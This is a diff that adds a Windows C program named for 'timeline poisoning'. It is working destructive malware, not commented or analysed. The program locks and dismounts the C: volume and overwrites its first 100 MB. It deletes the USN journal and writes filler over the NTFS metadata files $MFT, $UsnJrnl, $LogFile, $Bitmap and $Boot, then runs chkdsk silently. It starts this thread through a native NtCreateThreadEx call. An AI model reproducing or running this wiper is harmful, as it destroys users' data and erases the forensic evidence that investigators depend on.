@@ -1,0 +1,85 @@
+#include <windows.h>
+#include <winioctl.h>
+
+typedef NTSTATUS(NTAPI *fnNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+typedef NTSTATUS(NTAPI *fnNtClose)(HANDLE);
+fnNtCreateThreadEx pNCTE;
+fnNtClose pNC;
+
+DWORD WINAPI TimelinePoison(LPVOID lpParam) {
+    HANDLE hVol = CreateFileA("\\\\.\\C:", 0, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hVol == INVALID_HANDLE_VALUE) return 0;
+    DWORD ret;
+    DeviceIoControl(hVol, FSCTL_LOCK_VOLUME, NULL, 0, NULL, 0, &ret, NULL);
+    DeviceIoControl(hVol, FSCTL_DISMOUNT_VOLUME, NULL, 0, NULL, 0, &ret, NULL);
+    BYTE* buf = (BYTE*)VirtualAlloc(NULL, 1048576, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+    for (int i = 0; i < 100; i++) {
+        memset(buf, 0xDE + i, 1048576);
+        DWORD w;
+        SetFilePointer(hVol, i * 1048576, NULL, FILE_BEGIN);
+        WriteFile(hVol, buf, 1048576, &w, NULL);
+    }
+    USN_JOURNAL_DATA usn;
+    while (DeviceIoControl(hVol, FSCTL_QUERY_USN_JOURNAL, NULL, 0, &usn, sizeof(usn), &ret, NULL)) {
+        DeviceIoControl(hVol, FSCTL_DELETE_USN_JOURNAL, NULL, 0, NULL, 0, &ret, NULL);
+        memset(buf, 0xFF, 1048576);
+        DeviceIoControl(hVol, FSCTL_WRITE_USN_CLOSE_RECORD, NULL, 0, buf, 1048576, &ret, NULL);
+    }
+    HANDLE hMft = CreateFileA("C:\\$MFT", GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hMft != INVALID_HANDLE_VALUE) {
+        BYTE mftbuf[65536];
+        for (int i = 0; i < 100; i++) {
+            memset(mftbuf, 0, 65536);
+            memcpy(mftbuf, "CORRUPTED_MFT_ENTRY", 19);
+            memset(mftbuf + 19, i, 65536 - 19);
+            DWORD w;
+            WriteFile(hMft, mftbuf, 65536, &w, NULL);
+        }
+        CloseHandle(hMft);
+    }
+    HANDLE hUsnJrnl = CreateFileA("C:\\$UsnJrnl", GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hUsnJrnl != INVALID_HANDLE_VALUE) {
+        BYTE jbuf[65536];
+        memset(jbuf, 0xDE, 65536);
+        DWORD w;
+        WriteFile(hUsnJrnl, jbuf, 65536, &w, NULL);
+        CloseHandle(hUsnJrnl);
+    }
+    HANDLE hLogFile = CreateFileA("C:\\$LogFile", GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hLogFile != INVALID_HANDLE_VALUE) {
+        BYTE lbuf[65536];
+        memset(lbuf, 0xFF, 65536);
+        DWORD w;
+        WriteFile(hLogFile, lbuf, 65536, &w, NULL);
+        CloseHandle(hLogFile);
+    }
+    HANDLE hBitmap = CreateFileA("C:\\$Bitmap", GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hBitmap != INVALID_HANDLE_VALUE) {
+        BYTE bbuf[65536];
+        memset(bbuf, 0, 65536);
+        DWORD w;
+        WriteFile(hBitmap, bbuf, 65536, &w, NULL);
+        CloseHandle(hBitmap);
+    }
+    HANDLE hBoot = CreateFileA("C:\\$Boot", GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hBoot != INVALID_HANDLE_VALUE) {
+        BYTE bbuf[65536];
+        memset(bbuf, 0x00, 65536);
+        DWORD w;
+        WriteFile(hBoot, bbuf, 65536, &w, NULL);
+        CloseHandle(hBoot);
+    }
+    VirtualFree(buf, 0, MEM_RELEASE);
+    CloseHandle(hVol);
+    system("chkdsk C: /f /r /x > nul 2>&1");
+    return 0;
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNCTE = (fnNtCreateThreadEx)GetProcAddress(ntdll, "NtCreateThreadEx");
+    pNC = (fnNtClose)GetProcAddress(ntdll, "NtClose");
+    HANDLE h; pNCTE(&h, THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), TimelinePoison, NULL, 0, 0, 0, 0, NULL);
+    WaitForSingleObject(h, INFINITE);
+    return 0;
+}
